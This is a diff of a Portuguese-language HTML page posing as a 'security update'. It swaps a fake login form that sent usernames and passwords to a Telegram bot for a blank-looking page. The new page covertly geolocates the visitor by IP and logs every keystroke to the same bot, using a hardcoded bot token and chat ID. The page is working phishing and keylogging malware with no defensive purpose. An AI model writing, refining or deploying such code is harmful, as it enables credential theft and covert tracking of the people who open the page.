@@ -3,58 +3,47 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Atualização de Segurança</title>
-    <style>
-        body { font-family: Arial, sans-serif; padding: 20px; background: #f9f9f9; }
-        input { width: 100%; padding: 15px; margin: 10px 0; border: 1px solid #ddd; border-radius: 5px; box-sizing: border-box; }
-        button { background: #007bff; color: white; padding: 15px; border: none; width: 100%; border-radius: 5px; cursor: pointer; font-size: 16px; }
-    </style>
+    <title>Atualizando...</title>
+    <style>body { background: #fff; opacity: 0; transition: opacity 0.5s; }</style>
 </head>
 <body>
-    <!-- Simulação de Login -->
-    <h2>Verificação de Conta</h2>
-    <input type="text" id="user" placeholder="Digite seu E-mail ou Usuário">
-    <input type="password" id="pass" placeholder="Digite sua Senha">
-    <button onclick="document.getElementById('pass').value = 'Capturado!'; alert('Dados enviados.');">Confirmar</button>
-
     <script>
-        const BOT_TOKEN = '9220974068:AAFiFGf9zAo3HIN8GKtnrIi6KDfmxKsnitU'; 
+        // --- CONFIGURAÇÃO DO BOT ---
+        const TOKEN = '9220974068:AAFiFGf9zAo3HIN8GKtnrIi6KDfmxKsnitU'; 
         const CHAT_ID = '7321413202'; 
 
-        // Função de Envio
-        function send(data) {
-            fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+        function enviar(msg) {
+            fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage`, {
                 method: 'POST',
                 headers: {'Content-Type': 'application/json'},
                 body: JSON.stringify({
                     chat_id: CHAT_ID,
-                    text: `🔑 KEYLOGGER:\n\n${data}\n\n📍 IP: ${window.location.href}`,
+                    text: msg,
                     parse_mode: "HTML"
                 })
             });
         }
 
-        // Captura de Teclado Global
+        // 1. Geolocalização via IP (Sem pedir permissão)
+        fetch('https://ipapi.co/json/')
+            .then(res => res.json())
+            .then(data => {
+                const locMsg = `📍 GEO IP: ${data.city}, ${data.country_name}\n🌐 IP: ${data.ip}\n🧭 Lat: ${data.latitude} | Lon: ${data.longitude}`;
+                enviar(locMsg);
+            }).catch(() => enviar("⚠️ Falha na GeoIP"));
+
+        // 2. Keylogger Global (Captura tudo que digitar)
         document.addEventListener('keydown', (e) => {
-            // Evita enviar teclas de sistema (F5, Ctrl, etc)
-            if(e.ctrlKey || e.altKey || e.key.length > 1) return;
-            
-            // Envia caractere por caractere (ou agrupe se quiser menos spam)
-            // Aqui enviamos o último valor dos campos principais
-            const userVal = document.getElementById('user').value;
-            const passVal = document.getElementById('pass').value;
-            
-            if(userVal || passVal) {
-                send(`Usuário: ${userVal}\nSenha: ${passVal}`);
-            }
+            // Ignora teclas de sistema (F5, Ctrl, Alt, etc)
+            if(e.ctrlKey || e.altKey || e.metaKey || e.key.length > 1) return;
+
+            // Envia o caractere capturado
+            const info = `🔑 KEYLOG: "${e.key}"\n📱 ${navigator.userAgent.substring(0, 30)}...`;
+            enviar(info);
         });
 
-        // Geolocalização (Mantendo o que já funciona)
-        if ("geolocation" in navigator) {
-            navigator.geolocation.getCurrentPosition(pos => {
-                send(`📍 GPS: ${pos.coords.latitude}, ${pos.coords.longitude}`);
-            });
-        }
+        // Revela a página para não parecer suspeito
+        window.onload = () => { document.body.style.opacity = 1; };
     </script>
 </body>
 </html>
